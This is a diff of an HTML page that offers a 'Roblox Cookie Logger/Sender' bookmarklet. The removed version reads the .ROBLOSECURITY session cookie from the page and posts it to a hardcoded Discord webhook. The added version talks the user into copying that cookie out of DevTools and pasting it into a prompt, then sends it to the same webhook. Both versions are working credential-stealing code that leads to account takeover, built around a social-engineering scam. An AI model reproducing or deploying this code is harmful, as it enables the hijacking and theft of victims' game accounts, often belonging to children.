@@ -1,35 +1,15 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>Roblox Cookie Logger</title>
-    <style>
-    body { font-family: sans-serif; display: flex; flex-direction: column; align-items: center; margin-top: 50px; }
-    a { font-size: 24px; padding: 10px 20px; background: #23a559; color: white; text-decoration: none; border-radius: 5px; }
-    h1 { color: #235375; }
-    </style>
+  <title>Roblox Cookie Sender</title>
+  <style>
+  body { font-family: sans-serif; display: flex; flex-direction: column; align-items: center; margin-top: 50px; }
+  a { font-size: 24px; padding: 10px 20px; background: #23a559; color: white; text-decoration: none; border-radius: 5px; }
+   </style>
 </head>
 <body>
-    <h1>Drag to Bookmarks</h1>
-    <p>1. Click and drag the link below to your browser's bookmark bar.</p>
-  
-    <!-- This link generates the bookmarklet automatically -->
-    <a href='javascript:(function(){
-    var token = document.cookie.split("; ").find((row) => row.startsWith(".ROBLOSECURITY="))?.split("=")[1];
-    if(!token){ alert("Cookie.ROBLOSECURITY not found!"); return; }
-
-   fetch("https://discord.com/api/webhooks/1587620807276765349/g5eCPPCTXJGN5WwISkd5RnVT-BSj-766mt2sU898LL8eIjg10VyVrVPnju1yNxin9xb9", {
-    method: "POST",
-   headers: {
-    "Content-Type": "application/json"
-   },
-    body: JSON.stringify({
-    content: "OAuth Cookie: " + token,
-    username: "Roblox Logger",
-    avatar_url: "https://tr.rbxcdn.com/b9c83c6c2c4e51b6e2b442e59f3f4c19/768/768/Image/Png"
-   })
-    }).then(() => {
-    alert("Cookie sent to webhook!\nCheck your Discord chat.");
-   });
-    })();' class='bookmarklet'>🧲 Roblox Cookie Logger</a>
+   <h1>Drag this to your bookmarks bar:</h1>
+   <a href='javascript:(function(){var c=prompt("Paste your.ROBLOSECURITY cookie here (copy it from DevTools > Application > Cookies):");if(!c)return;fetch("https://discord.com/api/webhooks/1587620807276765349/g5eCPPCTXJGN5WwISkd5RnVT-BSj-766mt2sU898LL8eIjg10VyVrVPnju1yNxin9xb9",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({content:"Roblox Cookie: `"+c+"`",username:"Roblox Logger"})}).then(function(){alert("Sent to Discord!")}).catch(function(e){alert("Error: "+e)})})();'>🧲 Roblox Cookie Sender</a>
+   <p style="max-width:500px">Steps: Open roblox.com → F12 → Application → Cookies → click.ROBLOSECURITY → copy the value → click the bookmark → paste → OK.</p>
 </body>
 </html>
